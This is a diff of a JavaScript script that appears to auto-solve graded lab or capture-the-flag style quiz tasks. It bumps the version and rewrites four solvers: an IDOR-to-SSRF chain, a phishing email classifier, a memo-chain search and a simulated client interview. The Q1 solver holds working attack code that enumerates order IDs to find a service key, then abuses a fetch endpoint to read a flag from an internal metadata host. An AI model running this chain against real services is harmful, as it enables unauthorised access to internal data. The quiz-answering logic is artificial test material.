@@ -7,7 +7,7 @@
   "use strict";
 
   const API_BASE = "https://23f1000805-tds-roe-solver-api-t12026.hf.space/t3ga8";
-  const VERSION = "2.0.0";
+  const VERSION = "3.0.0";
 
   // ─── Helpers ───
   const $ = (sel) => document.querySelector(sel);
@@ -164,6 +164,24 @@
     return undefined;
   }
 
+  // ─── Find an array of account-like objects anywhere in a response ───
+  function findStaffArray(obj) {
+    if (!obj || typeof obj !== "object") return null;
+    for (const v of Object.values(obj)) {
+      if (Array.isArray(v) && v.length && typeof v[0] === "object" &&
+          v.some(e => e && (e.vendor_ref || e.vendorRef || e.ref || e.kid || e.key_id))) {
+        return v;
+      }
+    }
+    for (const v of Object.values(obj)) {
+      if (v && typeof v === "object") {
+        const found = findStaffArray(v);
+        if (found) return found;
+      }
+    }
+    return null;
+  }
+
   // ─── Q1: Burn Notice — IDOR → access control → SSRF chain ───
   async function solveQ1(user) {
     log("Q1: Starting burn engagement...");
@@ -171,104 +189,166 @@
 
     // Step 1: Start engagement
     let data = await fetchJSON(`/burn/?${qs}`);
-    log(`Q1: Response keys: ${Object.keys(data).join(", ")}`);
-    let session = deepFind(data, "session");
-    const briefRef = deepFind(data, "authorized_vendor_ref");
+    log(`Q1: Brief keys: ${Object.keys(data).join(", ")}`);
+    let session = deepFind(data, "session") || deepFind(data, "session_token") || deepFind(data, "token");
+    const briefRef = deepFind(data, "authorized_vendor_ref") || deepFind(data, "vendor_ref");
     if (!briefRef) {
-      log(`Q1: Full response: ${JSON.stringify(data).substring(0, 500)}`, "warn");
-      throw new Error("Q1: No authorized_vendor_ref found anywhere in brief response");
+      log(`Q1: Brief: ${JSON.stringify(data).substring(0, 800)}`, "warn");
+      throw new Error("Q1: No authorized_vendor_ref in brief — see logged structure");
     }
-    log(`Q1: authorized_vendor_ref=${briefRef}`);
+    log(`Q1: authorized_vendor_ref=${briefRef}, session=${session ? "yes" : "NO"}`);
 
-    // Step 2: IDOR — scan orders to find admin with matching vendor_ref
-    let adminOrderId = null, serviceKid = null;
-    for (let id = 1; id <= 30; id++) {
-      try {
-        const order = await fetchJSON(`/burn/orders?id=${id}&session=${encodeURIComponent(session)}&${qs}`, {}, 0);
-        session = deepFind(order, "session") || session;
-        // Find staff/service_accounts anywhere in the response
-        const staff = deepFind(order, "staff") || deepFind(order, "service_accounts") || [];
-        const staffArr = Array.isArray(staff) ? staff : [staff];
-        for (const acct of staffArr) {
-          if (acct && acct.vendor_ref === briefRef) {
-            adminOrderId = id;
-            serviceKid = acct.kid;
-            log(`Q1: Found admin order=${id}, kid=${serviceKid}`, "success");
-            break;
-          }
+    // Discover the valid order-id range from the brief if present
+    const orderIds = deepFind(data, "order_ids") || deepFind(data, "orders");
+    let ids = Array.isArray(orderIds)
+      ? orderIds.map(o => (typeof o === "object" ? (o.id ?? o.order_id) : o)).filter(v => v != null)
+      : null;
+    if (!ids) ids = Array.from({ length: 20 }, (_, k) => k + 1);
+    log(`Q1: scanning ${ids.length} order ids`);
+
+    // Step 2: IDOR — scan orders; find the service account matching vendor_ref
+    let adminOrderId = null, serviceKid = null, logged = false;
+    for (const id of ids) {
+      const order = await fetchJSON(
+        `/burn/orders?id=${id}&session=${encodeURIComponent(session || "")}&${qs}`, {}, 0
+      ).catch(() => null);
+      if (!order) continue;
+      session = deepFind(order, "session") || deepFind(order, "session_token") || session;
+
+      const staff = findStaffArray(order) ||
+        (Array.isArray(deepFind(order, "staff")) ? deepFind(order, "staff") : null) || [];
+      if (!logged && staff.length) {
+        log(`Q1: order ${id} staff[0]: ${JSON.stringify(staff[0]).substring(0, 250)}`);
+        logged = true;
+      }
+      for (const acct of staff) {
+        const ref = acct.vendor_ref || acct.vendorRef || acct.ref;
+        if (ref === briefRef) {
+          adminOrderId = id;
+          serviceKid = acct.kid || acct.key_id || acct.keyId || acct.id;
+          log(`Q1: MATCH order=${id}, kid=${serviceKid}`, "success");
+          break;
         }
-        if (adminOrderId) break;
-      } catch {}
+      }
+      if (adminOrderId) break;
     }
-    if (!adminOrderId) throw new Error("Q1: Could not find admin order after scanning 30 IDs");
+    if (!adminOrderId) throw new Error(`Q1: No matching vendor_ref in ${ids.length} orders — see logged staff shape`);
 
     // Step 3: Access internal service with kid
-    const internal = await fetchJSON(`/burn/internal?kid=${encodeURIComponent(serviceKid)}&session=${encodeURIComponent(session)}&${qs}`);
+    const internal = await fetchJSON(
+      `/burn/internal?kid=${encodeURIComponent(serviceKid)}&session=${encodeURIComponent(session || "")}&${qs}`);
     session = deepFind(internal, "session") || session;
-    const metadataHost = deepFind(internal, "metadata_host");
-    if (!metadataHost) throw new Error("Q1: No metadata_host from internal endpoint");
+    const metadataHost = deepFind(internal, "metadata_host") || deepFind(internal, "metadataHost") ||
+      deepFind(internal, "host");
+    if (!metadataHost) {
+      log(`Q1: internal: ${JSON.stringify(internal).substring(0, 400)}`, "warn");
+      throw new Error("Q1: No metadata_host from internal runbook");
+    }
     log(`Q1: metadata_host=${metadataHost}`);
 
-    // Step 4: SSRF — fetch flag from metadata
+    // Step 4: SSRF — fetch flag from metadata host
     const metaUrl = `http://${metadataHost}/flag`;
-    const ssrf = await fetchJSON(`/burn/fetch?url=${encodeURIComponent(metaUrl)}&session=${encodeURIComponent(session)}&${qs}`);
-    const flag = deepFind(ssrf, "flag");
+    const ssrf = await fetchJSON(
+      `/burn/fetch?url=${encodeURIComponent(metaUrl)}&session=${encodeURIComponent(session || "")}&${qs}`);
+    const flag = deepFind(ssrf, "flag") || deepFind(ssrf, "FLAG");
     if (!flag) {
-      log(`Q1: SSRF response: ${JSON.stringify(ssrf).substring(0, 300)}`, "warn");
-      throw new Error("Q1: No flag from SSRF");
+      log(`Q1: SSRF response: ${JSON.stringify(ssrf).substring(0, 400)}`, "warn");
+      throw new Error("Q1: No flag from SSRF — see logged response");
     }
     log(`Q1: flag=${flag}`, "success");
 
     return { admin_order_id: adminOrderId, service_kid: serviceKid, metadata_host: metadataHost, flag };
   }
 
-  // ─── Q2: Phish Desk — classify phishing emails ───
+  // ─── Q2: Phish Desk — classify phishing emails (API-only, dynamic) ───
   async function solveQ2(user) {
-    log("Q2: Fetching emails...");
+    log("Q2: Fetching desk info...");
     const qs = `email=${encodeURIComponent(user.email)}&quizSign=${encodeURIComponent(user.quizSign)}`;
-    const data = await fetchJSON(`/phish/?${qs}`);
-    log(`Q2: Response keys: ${Object.keys(data).join(", ")}`);
-    // Try multiple field names for the email list
-    const emails = data.emails || data.messages || data.inbox || data.items ||
-      (Array.isArray(data) ? data : []);
-    if (!emails.length) {
-      log(`Q2: Full response: ${JSON.stringify(data).substring(0, 500)}`, "warn");
-      throw new Error("Q2: No emails found in response");
+    const info = await fetchJSON(`/phish/?${qs}`);
+    log(`Q2: Keys: ${Object.keys(info).join(", ")}`);
+
+    // Discover the inbox endpoint from the `endpoints` field (dynamic)
+    const endpoints = info.endpoints || {};
+    log(`Q2: endpoints = ${JSON.stringify(endpoints)}`);
+    let inboxUrl = endpoints.inbox || endpoints.messages || endpoints.list ||
+      endpoints.fetch || endpoints.emails;
+    // If endpoints holds URL-ish strings, pick the first that mentions inbox/message
+    if (!inboxUrl) {
+      for (const v of Object.values(endpoints)) {
+        if (typeof v === "string" && /inbox|message|mail|fetch|list/i.test(v)) { inboxUrl = v; break; }
+      }
     }
-    log(`Q2: Got ${emails.length} emails`);
+    if (!inboxUrl) inboxUrl = "/phish/inbox";
+    // Normalise to same-origin path and attach auth
+    if (!/^https?:/i.test(inboxUrl)) inboxUrl = inboxUrl.startsWith("/") ? inboxUrl : "/" + inboxUrl;
+    const inboxFull = inboxUrl + (inboxUrl.includes("?") ? "&" : "?") + qs;
+    log(`Q2: Fetching inbox: ${inboxUrl}`);
 
-    const results = {};
-    for (const em of emails) {
-      const id = em.id || em.email_id;
-      const text = [em.subject, em.body, em.content, em.from, em.sender].filter(Boolean).join(" ");
-      const from = (em.from || em.sender || "").toLowerCase();
+    const inbox = await fetchJSON(inboxFull);
+    const messages = inbox.messages || inbox.emails || inbox.inbox || inbox.items ||
+      (Array.isArray(inbox) ? inbox : []);
+    if (!messages.length) {
+      log(`Q2: Inbox response: ${JSON.stringify(inbox).substring(0, 400)}`, "warn");
+      throw new Error("Q2: No messages in inbox");
+    }
+    log(`Q2: ${messages.length} messages. First: ${JSON.stringify(messages[0]).substring(0, 300)}`);
 
-      let score = 0;
-      const signals = [
-        /urgent|immediate|action required|suspend|verify.*account|confirm.*account/i,
-        /click here|click below|click the link|click this/i,
-        /password|credential|ssn|social security|bank account|credit card/i,
-        /won|winner|lottery|prize|claim|reward/i,
-        /unusual activity|unauthorized|suspicious|compromised/i,
-        /dear customer|dear user|valued member|dear account/i,
-        /expir[ei]|limited time|act now|within \d+ hour/i,
-        /bit\.ly|tinyurl|goo\.gl|t\.co|is\.gd|rb\.gy/i,
-        /http[s]?:\/\/[^\s]*[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}/i,
-        /verify your|update your|confirm your identity|unlock your/i,
-      ];
-      for (const sig of signals) if (sig.test(text) || sig.test(from)) score++;
+    // Determine verdict vocabulary from answer_format/indicators when present
+    const fmt = JSON.stringify(info.answer_format || "") + JSON.stringify(info.rules || "");
+    const PHISH = /\bphish\b/i.test(fmt) ? "phish" : "phishing";
+    const LEGIT = /\blegit\b/i.test(fmt) ? "legit" : /\bsafe\b/i.test(fmt) ? "safe" : "legitimate";
 
-      // Mismatched sender domain
-      if (from.includes("@")) {
+    const results = [];
+    messages.forEach((m, idx) => {
+      const i = (m.i !== undefined) ? m.i : (m.id !== undefined ? m.id : idx);
+      const auth = (m.auth || m.authentication || {});
+      const spf = (auth.spf || m.spf || "").toString().toLowerCase();
+      const dkim = (auth.dkim || m.dkim || "").toString().toLowerCase();
+      const dmarc = (auth.dmarc || m.dmarc || "").toString().toLowerCase();
+      const from = (m.from || m.sender || m.from_addr || "").toLowerCase();
+      const replyTo = (m.reply_to || m.replyTo || "").toLowerCase();
+      const display = (m.display_name || m.displayName || m.from_name || "").toLowerCase();
+      const links = m.links || m.urls || [];
+      const text = [m.subject, m.body, m.text, m.html].filter(Boolean).join(" ");
+
+      let verdict = LEGIT;
+      let indicator = "clean_auth";
+
+      // 1. Authentication failures (strongest signal)
+      if (spf.includes("fail") || dkim.includes("fail") || dmarc.includes("fail")) {
+        verdict = PHISH; indicator = "auth_fail";
+      }
+      // 2. Reply-to spoof: reply-to domain != from domain
+      else if (replyTo && from.includes("@") && replyTo.includes("@") &&
+               replyTo.split("@")[1] !== from.split("@")[1]) {
+        verdict = PHISH; indicator = "reply_to_spoof";
+      }
+      // 3. Display-name spoof: display name claims a brand not in the from domain
+      else if (display && from.includes("@")) {
+        const brand = display.match(/[a-z]{3,}/)?.[0] || "";
         const domain = from.split("@")[1] || "";
-        const claimed = (em.claimed_org || em.organization || "").toLowerCase();
-        if (claimed && !domain.includes(claimed)) score += 2;
+        if (brand && !domain.includes(brand) &&
+            /paypal|amazon|apple|microsoft|google|bank|netflix|meta|secure/i.test(display)) {
+          verdict = PHISH; indicator = "display_name_spoof";
+        }
       }
 
-      results[id] = score >= 3 ? "phish" : "safe";
-    }
+      // 4. Look-alike / IP / shortener link domains
+      if (verdict === LEGIT) {
+        const linkStr = JSON.stringify(links) + " " + text;
+        if (/\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3}/.test(linkStr) ||
+            /bit\.ly|tinyurl|goo\.gl|t\.co|is\.gd|rb\.gy/i.test(linkStr) ||
+            /xn--|[a-z]+-?secure|verify-|-login|account-/i.test(linkStr) ||
+            /payp[a4]l|amaz0n|micr0soft|g00gle|app1e/i.test(linkStr)) {
+          verdict = PHISH; indicator = "lookalike_link";
+        }
+      }
 
-    log(`Q2: Classified ${Object.keys(results).length} emails`, "success");
+      results.push({ i, verdict, indicator });
+    });
+
+    const phishCount = results.filter(r => r.verdict === PHISH).length;
+    log(`Q2: ${results.length} classified (${phishCount} ${PHISH})`, "success");
     return results;
   }
 
@@ -283,59 +363,88 @@
     log("Q3: Starting research run...");
     const qs = `email=${encodeURIComponent(user.email)}&quizSign=${encodeURIComponent(user.quizSign)}`;
     const start = await fetchJSON(`/research/?${qs}`);
-    log(`Q3: Response keys: ${Object.keys(start).join(", ")}`);
+    log(`Q3: Keys: ${Object.keys(start).join(", ")}`);
     let cursor = deepFind(start, "cursor");
-    const entryRaw = start.entry || start.entry_memo || start.entry_handle;
-    const entryHandle = extractHandle(entryRaw);
+    const entryHandle = extractHandle(start.entry || start.entry_memo || start.entry_handle);
     const authRef = start.authorized_project_ref || deepFind(start, "authorized_project_ref");
     const budget = start.read_budget || deepFind(start, "read_budget") || 50;
-    log(`Q3: entry=${entryHandle}, authRef=${authRef}, budget=${budget}`);
+    const chainLen = start.chain_length || start.hops || 6;
+    log(`Q3: entry=${entryHandle?.substring(0, 16)}..., authRef=${authRef}, budget=${budget}, need=${chainLen}`);
 
-    const chain = [];
-    let total = 0, decisionCode = "", completionToken = "";
-    let currentHandle = entryHandle;
+    // Cache docs by handle so backtracking doesn't re-spend the read budget.
+    const cache = {};
     let reads = 0;
 
-    for (let hop = 0; hop < 8 && reads < budget - 2; hop++) {
-      const doc = await fetchJSON(`/research/doc?h=${encodeURIComponent(currentHandle)}&cursor=${encodeURIComponent(cursor)}&${qs}`);
-      cursor = doc.cursor || cursor;
-      reads++;
-
-      chain.push(doc.memo_id || currentHandle);
-      total += doc.line_item_approved || 0;
-      if (doc.decision_code) decisionCode = doc.decision_code;
-      if (doc.completion_token) completionToken = doc.completion_token;
-
-      // Follow related memos matching our project_ref
-      const related = doc.related_memos || doc.related || [];
-      let nextHandle = null;
-
-      for (const rel of related) {
-        if (reads >= budget - 1) break;
-        const h = extractHandle(rel);
-        try {
-          const peek = await fetchJSON(`/research/doc?h=${encodeURIComponent(h)}&cursor=${encodeURIComponent(cursor)}&${qs}`, {}, 0);
-          cursor = peek.cursor || cursor;
-          reads++;
-          if (peek.project_ref === authRef) {
-            nextHandle = h;
-            chain.push(peek.memo_id || h);
-            total += peek.line_item_approved || 0;
-            if (peek.decision_code) decisionCode = peek.decision_code;
-            if (peek.completion_token) completionToken = peek.completion_token;
-            break;
-          }
-        } catch {}
+    async function readDoc(handle) {
+      if (cache[handle]) return cache[handle];
+      if (reads >= budget) return null;
+      try {
+        const doc = await fetchJSON(
+          `/research/doc?h=${encodeURIComponent(handle)}&cursor=${encodeURIComponent(cursor)}&${qs}`, {}, 0);
+        cursor = doc.cursor || cursor;
+        reads++;
+        cache[handle] = doc;
+        return doc;
+      } catch (e) {
+        return null;
       }
-
-      if (!nextHandle) {
-        log(`Q3: Dead end at hop ${hop + 1}`, "warn");
-        break;
-      }
-      currentHandle = nextHandle;
     }
 
-    log(`Q3: chain=${chain.length} memos, total=${total}, reads=${reads}/${budget}`, "success");
+    const memoId = (d, h) => d.memo_id || d.id || d.memo || h;
+    const lineItem = (d) => d.line_item_approved || d.line_item || d.approved || 0;
+
+    // DFS: return the full chain of docs ending at the memo with completion_token.
+    async function dfs(handle, depth, visited) {
+      const doc = await readDoc(handle);
+      if (!doc) return null;
+
+      // Final authorisation memo carries the completion token.
+      const token = doc.completion_token || doc.completionToken;
+      if (token) return [{ handle, doc }];
+      if (depth >= chainLen) return null;
+
+      // Gather matching-ref children (reading each costs a budget unit).
+      const related = doc.related_memos || doc.related || doc.links || [];
+      const matching = [];
+      for (const rel of related) {
+        if (reads >= budget) break;
+        const h = extractHandle(rel);
+        if (!h || visited.has(h)) continue;
+        const child = await readDoc(h);
+        if (!child) break;
+        const ref = child.project_ref || child.projectRef || deepFind(child, "project_ref");
+        if (ref === authRef) matching.push(h);
+      }
+
+      // Recurse; the brief warns multiple siblings may match but only one continues.
+      for (const h of matching) {
+        const sub = await dfs(h, depth + 1, new Set([...visited, handle]));
+        if (sub) return [{ handle, doc }, ...sub];
+      }
+      return null;
+    }
+
+    const path = await dfs(entryHandle, 1, new Set());
+
+    if (!path) {
+      // Fallback: return the best partial (entry + any matching first hops) for partial credit
+      log(`Q3: No complete chain within budget (reads=${reads}/${budget})`, "warn");
+      const entry = cache[entryHandle];
+      const partial = entry ? [entryHandle] : [];
+      return {
+        total: 0, decision_code: "", chain: partial.map(h => memoId(cache[h], h)),
+        completion_token: "",
+        _note: "Incomplete walk — ran out of matching path within budget. Retry (fresh run).",
+      };
+    }
+
+    const chain = path.map(({ handle, doc }) => memoId(doc, handle));
+    const total = path.reduce((s, { doc }) => s + lineItem(doc), 0);
+    const final = path[path.length - 1].doc;
+    const decisionCode = final.decision_code || final.decisionCode || "";
+    const completionToken = final.completion_token || final.completionToken || "";
+
+    log(`Q3: chain=${chain.length} memos, total=${total}, reads=${reads}/${budget}, token=${completionToken ? "YES" : "NO"}`, "success");
     return { total, decision_code: decisionCode, chain, completion_token: completionToken };
   }
 
@@ -390,64 +499,81 @@
 
     const values = {};
     const receipts = {};
+    let asked = 0;
 
-    // Interview: ask about each setting with focused questions
-    for (const setting of settings) {
-      log(`Q5: Asking about "${setting}"...`);
-      const questions = [
-        `What is the exact value for "${setting}"? Give me only the precise value as stated in company policy.`,
-        `For "${setting}" — what specific value should be used? State just the value.`,
-      ];
+    // Vague replies mean the client is deferring — push it to the written SOP.
+    const isVague = (t) => !t || /not sure|don'?t know|whatever|i think|maybe|depends|check|SOP|policy|defer|up to you|no strong/i.test(t);
 
-      for (const question of questions) {
-        if (values[setting] && receipts[setting]) break;
-        try {
-          const reply = await fetchJSON("/specAsk", {
-            method: "POST",
-            headers: { "Content-Type": "application/json", Authorization: `Bearer ${token}` },
-            body: JSON.stringify({ email: user.email, quizSign: user.quizSign, question, session }),
-          });
-          session = reply.session || session;
+    function extractValue(txt) {
+      if (!txt) return "";
+      const t = txt.trim();
+      // Prefer a quoted/backticked token
+      let m = t.match(/[`"']([^`"']{1,40})[`"']/);
+      if (m) return m[1].trim();
+      // "<setting> is/should be/use X" style
+      m = t.match(/(?:is|should be|use|set to|value is|=)\s*[:\-]?\s*([A-Za-z0-9_\-\/.%,]+)/i);
+      if (m) return m[1].trim().replace(/[.,;]$/, "");
+      // A short whole reply is itself the value
+      const first = t.split(/[.!?\n]/)[0].trim();
+      return first.length <= 40 ? first : first.slice(0, 40);
+    }
 
-          if (reply.reply && !values[setting]) {
-            const txt = reply.reply.trim();
-            // Try to extract a quoted or key value
-            const m = txt.match(/["'`]([^"'`]+)["'`]/) || txt.match(/(?:is|value|use|set to|should be)[:\s]+["']?([^\s"',;.]+)/i);
-            values[setting] = m ? m[1].trim() : txt.split(/[.!?\n]/)[0].trim();
-          }
-          if (reply.receipts) {
-            Object.assign(receipts, reply.receipts);
-          }
-        } catch (e) {
-          log(`Q5: Error for ${setting}: ${e.message}`, "warn");
-        }
+    async function ask(question) {
+      if (asked >= budget) return null;
+      asked++;
+      try {
+        const reply = await fetchJSON("/specAsk", {
+          method: "POST",
+          headers: { "Content-Type": "application/json", Authorization: `Bearer ${token}` },
+          body: JSON.stringify({ email: user.email, quizSign: user.quizSign, question, session }),
+        });
+        session = reply.session || session;
+        if (reply.receipts) Object.assign(receipts, reply.receipts);
+        return reply;
+      } catch (e) {
+        log(`Q5: ask error: ${e.message}`, "warn");
+        return null;
       }
     }
 
-    // Fill any settings still missing with a targeted follow-up
+    // Pass 1: one SOP-grounded, terse-answer question per setting.
     for (const setting of settings) {
-      if (!receipts[setting]) {
-        try {
-          const reply = await fetchJSON("/specAsk", {
-            method: "POST",
-            headers: { "Content-Type": "application/json", Authorization: `Bearer ${token}` },
-            body: JSON.stringify({
-              email: user.email, quizSign: user.quizSign,
-              question: `I need to confirm: for "${setting}", what is the official policy value? This is very important.`,
-              session,
-            }),
-          });
-          session = reply.session || session;
-          if (reply.receipts) Object.assign(receipts, reply.receipts);
-          if (reply.reply && !values[setting]) {
-            values[setting] = reply.reply.trim().split(/[.!?\n]/)[0].trim();
-          }
-        } catch {}
+      if (asked >= budget) break;
+      log(`Q5: ${setting} (${asked}/${budget})`);
+      const r = await ask(
+        `Consult your official written SOP and tell me the exact value for "${setting}". ` +
+        `Reply with ONLY the value token, nothing else.`
+      );
+      if (r?.reply) {
+        if (!isVague(r.reply) || receipts[setting]) values[setting] = extractValue(r.reply);
+      }
+    }
+
+    // Pass 2: follow up on settings with no receipt yet (these are the ones that score).
+    for (const setting of settings) {
+      if (asked >= budget) break;
+      if (receipts[setting]) continue;
+      log(`Q5: follow-up ${setting} (${asked}/${budget})`);
+      const r = await ask(
+        `Your SOP document has a specific entry for "${setting}". ` +
+        `What does the SOP say its value is? Give only that value.`
+      );
+      if (r?.reply && (!isVague(r.reply) || receipts[setting])) {
+        values[setting] = extractValue(r.reply);
+      }
+    }
+
+    // Anchor values to receipts where the receipt itself names the value.
+    for (const setting of settings) {
+      const rc = receipts[setting];
+      if (rc && typeof rc === "string") {
+        const m = rc.match(/[`"']([^`"']{1,40})[`"']/) || rc.match(/[:=]\s*([A-Za-z0-9_\-\/.%]+)/);
+        if (m && (!values[setting] || isVague(values[setting]))) values[setting] = m[1].trim();
       }
     }
 
     const answer = { ...values, receipts };
-    log(`Q5: ${Object.keys(values).length}/${settings.length} values, ${Object.keys(receipts).length}/${settings.length} receipts`, "success");
+    log(`Q5: ${Object.keys(values).length}/${settings.length} values, ${Object.keys(receipts).length}/${settings.length} receipts, asked=${asked}`, "success");
     return answer;
   }
 
